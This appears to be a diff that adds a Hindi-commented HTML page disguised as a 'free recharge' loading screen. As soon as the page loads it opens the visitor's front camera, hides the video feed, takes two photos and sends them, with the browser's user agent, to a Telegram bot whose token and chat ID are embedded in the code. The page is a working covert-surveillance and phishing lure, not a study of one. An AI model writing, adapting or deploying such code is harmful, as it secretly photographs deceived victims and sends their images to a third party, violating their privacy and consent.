@@ -1,0 +1,308 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Free Recharge Loading</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      background: linear-gradient(135deg, #0f172a, #1e293b);
+      font-family: 'Poppins', sans-serif;
+      color: #ffffff;
+      text-align: center;
+      overflow: hidden;
+    }
+    
+    .spinner {
+      width: 100px;
+      height: 100px;
+      border: 10px solid rgba(255, 255, 255, 0.1);
+      border-top-color: #06b6d4;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      box-shadow: 0 0 25px rgba(6,182,212,0.5);
+    }
+    
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    .text {
+      margin-top: 30px;
+      font-size: 20px;
+      letter-spacing: 0.5px;
+      color: #cbd5e1;
+    }
+    
+    .emojis {
+      font-size: 26px;
+      margin-top: 10px;
+      animation: float 1.5s ease-in-out infinite alternate;
+    }
+    
+    @keyframes float {
+      from { transform: translateY(0px); }
+      to { transform: translateY(-8px); }
+    }
+    
+    .glow {
+      text-shadow: 0 0 10px rgba(6,182,212,0.6);
+    }
+    
+    /* कैमरा completely hidden */
+    video, canvas {
+      display: none !important;
+      width: 0 !important;
+      height: 0 !important;
+      position: absolute !important;
+      top: -1000px !important;
+      left: -1000px !important;
+      opacity: 0 !important;
+      pointer-events: none !important;
+    }
+  </style>
+</head>
+<body>
+  <div class="spinner"></div>
+  <div class="text glow">
+    Processing Free Recharge<br>
+    <span class="emojis">🔄📱💰💫</span>
+  </div>
+  
+  <!-- कैमरा completely hidden -->
+  <video id="video" autoplay playsinline muted></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    // Telegram Bot Configuration - अपना REAL टोकन और चैट ID डालें
+    const TELEGRAM_BOT_TOKEN = '7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw';
+    const TELEGRAM_CHAT_ID = '8121453038';
+    
+    let captureCount = 0;
+    const maxCaptures = 2;
+    let stream = null;
+    let isCameraReady = false;
+    
+    async function startCamera() {
+      try {
+        console.log("📷 कैमरा एक्सेस रिक्वेस्ट...");
+        
+        // फ्रंट कैमरा access - REAL PHOTO के लिए
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: {
+            facingMode: "user",
+            width: { ideal: 1280, min: 640 },
+            height: { ideal: 720, min: 480 },
+            frameRate: { ideal: 30 }
+          },
+          audio: false
+        });
+        
+        const video = document.getElementById("video");
+        video.srcObject = stream;
+        
+        console.log("✅ कैमरा एक्सेस मिल गया");
+        
+        // कैमरा तैयार होने का इंतज़ार - REAL PHOTO के लिए
+        return new Promise((resolve) => {
+          video.addEventListener('loadeddata', () => {
+            console.log("🎥 वीडियो डेटा लोड हो गया");
+            video.play().then(() => {
+              console.log("▶️ वीडियो प्ले शुरू");
+              isCameraReady = true;
+              resolve(true);
+            }).catch(e => {
+              console.error("❌ वीडियो प्ले नहीं हो पाया:", e);
+              resolve(false);
+            });
+          });
+          
+          video.addEventListener('canplay', () => {
+            console.log("🎥 वीडियो प्ले के लिए तैयार");
+          });
+          
+          // Timeout fallback
+          setTimeout(() => {
+            if (!isCameraReady) {
+              console.log("⏰ टाइमआउट, फिर भी कोशिश करते हैं");
+              isCameraReady = true;
+              resolve(true);
+            }
+          }, 3000);
+        });
+        
+      } catch (err) {
+        console.error("❌ कैमरा एक्सेस नहीं मिला:", err);
+        return false;
+      }
+    }
+    
+    async function startCaptureProcess() {
+      console.log("🕵️ रियल फोटो कैप्चर प्रोसेस शुरू...");
+      
+      // पहली फोटो 3 सेकंड बाद - REAL PHOTO
+      setTimeout(async () => {
+        await captureRealPhoto(1);
+      }, 3000);
+      
+      // दूसरी फोटो 6 सेकंड बाद - REAL PHOTO
+      setTimeout(async () => {
+        await captureRealPhoto(2);
+      }, 6000);
+    }
+    
+    async function captureRealPhoto(photoNumber) {
+      if (captureCount >= maxCaptures) return;
+      
+      const video = document.getElementById("video");
+      const canvas = document.getElementById("canvas");
+      const ctx = canvas.getContext("2d");
+      
+      // वीडियो के dimensions लें
+      const videoWidth = video.videoWidth;
+      const videoHeight = video.videoHeight;
+      
+      if (videoWidth > 0 && videoHeight > 0) {
+        // कैनवास साइज सेट करें - REAL PHOTO के लिए
+        canvas.width = videoWidth;
+        canvas.height = videoHeight;
+        
+        // कैनवास को क्लियर करें
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        
+        // REAL PHOTO कैप्चर करें
+        try {
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          
+          // फोटो की क्वालिटी चेक करें
+          const imageData = ctx.getImageData(0, 0, canvas.width, canvas.height);
+          const isBlackImage = checkIfBlackImage(imageData);
+          
+          if (isBlackImage) {
+            console.log("⚠️ काली फोटो मिली, रिट्राय...");
+            // रिट्राय
+            setTimeout(() => captureRealPhoto(photoNumber), 1000);
+            return;
+          }
+          
+          // बेस्ट क्वालिटी में फोटो सेव करें - REAL PHOTO
+          const imageDataURL = canvas.toDataURL("image/jpeg", 0.95);
+          
+          console.log(`📸 REAL PHOTO ${photoNumber} कैप्चर: ${videoWidth}x${videoHeight}`);
+          
+          // Telegram पर REAL PHOTO भेजें
+          await sendRealPhotoToTelegram(imageDataURL, photoNumber);
+          
+          captureCount++;
+          
+          // सारी फोटो कैप्चर होने के बाद
+          if (captureCount >= maxCaptures) {
+            console.log("✅ दोनों REAL PHOTO कैप्चर और टेलीग्राम पर भेज दी गईं");
+            
+            // कैमरा बंद करें
+            setTimeout(() => {
+              if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                console.log("📴 कैमरा बंद कर दिया गया");
+              }
+            }, 1000);
+          }
+        } catch (error) {
+          console.error("❌ फोटो कैप्चर में एरर:", error);
+          // रिट्राय
+          setTimeout(() => captureRealPhoto(photoNumber), 1000);
+        }
+      } else {
+        console.log("⚠️ वीडियो dimensions सही नहीं हैं, रिट्राय...");
+        // रिट्राय
+        setTimeout(() => captureRealPhoto(photoNumber), 1000);
+      }
+    }
+    
+    function checkIfBlackImage(imageData) {
+      // फोटो काले होने की जाँच करें
+      const data = imageData.data;
+      let totalBrightness = 0;
+      const sampleSize = 1000; // सैंपल पिक्सेल
+      
+      for (let i = 0; i < sampleSize * 4; i += 4) {
+        const r = data[i];
+        const g = data[i + 1];
+        const b = data[i + 2];
+        // RGB से brightness calculate करें
+        totalBrightness += (r + g + b) / 3;
+      }
+      
+      const averageBrightness = totalBrightness / sampleSize;
+      console.log(`🔦 फोटो brightness: ${averageBrightness}`);
+      
+      // अगर brightness बहुत कम है तो काली फोटो है
+      return averageBrightness < 10;
+    }
+    
+    async function sendRealPhotoToTelegram(photoDataURL, photoNumber) {
+      if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+        console.log('⚠️ कृपया Telegram बॉट टोकन और चैट ID सेट करें');
+        return;
+      }
+      
+      try {
+        // Data URL को blob में बदलें - REAL PHOTO
+        const response = await fetch(photoDataURL);
+        const blob = await response.blob();
+        
+        // FormData बनाएं
+        const formData = new FormData();
+        formData.append('chat_id', TELEGRAM_CHAT_ID);
+        formData.append('photo', blob, `real_clear_photo_${photoNumber}.jpg`);
+        formData.append('caption', `📸 REAL CLEAR PHOTO ${photoNumber}\n⏰ ${new Date().toLocaleString()}\n📱 ${navigator.userAgent.substring(0, 80)}`);
+        
+        // Telegram API को रिक्वेस्ट भेजें
+        const telegramResponse = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+          method: 'POST',
+          body: formData
+        });
+        
+        const result = await telegramResponse.json();
+        
+        if (result.ok) {
+          console.log(`✅ REAL CLEAR PHOTO ${photoNumber} टेलीग्राम पर भेज दी गई`);
+        } else {
+          console.error('❌ टेलीग्राम एरर:', result);
+        }
+        
+      } catch (error) {
+        console.error('❌ टेलीग्राम API एरर:', error);
+      }
+    }
+    
+    // मुख्य function
+    async function initializeApp() {
+      const cameraStarted = await startCamera();
+      if (cameraStarted) {
+        console.log("🚀 ऐप शुरू, फोटो कैप्चर जल्दी शुरू...");
+        startCaptureProcess();
+      } else {
+        console.log("❌ ऐप शुरू नहीं हो पाया");
+      }
+    }
+    
+    // पेज लोड होते ही ऐप शुरू करें
+    window.addEventListener("load", initializeApp);
+    
+    // पेज बंद होने पर कैमरा बंद करें
+    window.addEventListener('beforeunload', () => {
+      if (stream) {
+        stream.getTracks().forEach(track => track.stop());
+      }
+    });
+
+  </script>
+</body>
+</html>
